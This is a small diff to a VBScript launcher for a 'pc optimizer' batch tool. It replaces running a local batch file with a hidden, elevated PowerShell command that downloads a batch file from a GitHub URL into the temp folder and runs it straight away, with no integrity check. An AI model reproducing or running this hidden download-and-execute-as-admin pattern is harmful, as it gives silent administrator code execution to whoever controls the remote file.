@@ -1,5 +1,4 @@
 Set UAC = CreateObject("Shell.Application")
-Set fso = CreateObject("Scripting.FileSystemObject")
-scriptDir = fso.GetParentFolderName(WScript.ScriptFullName)
-batPath = fso.BuildPath(scriptDir, "pc optimizer.bat")
-UAC.ShellExecute "cmd.exe", "/c """ & batPath & """", "", "runas", 0
+url = "https://raw.githubusercontent.com/asvs-varr/pc-optimizer/main/pc%20optimizer.bat"
+cmd = "/c powershell -NoProfile -WindowStyle Hidden -Command ""$b = Join-Path $env:TEMP 'pc-opt.bat'; Invoke-WebRequest -Uri '" & url & "' -OutFile $b -UseBasicParsing; & $b"""
+UAC.ShellExecute "cmd.exe", cmd, "", "runas", 0
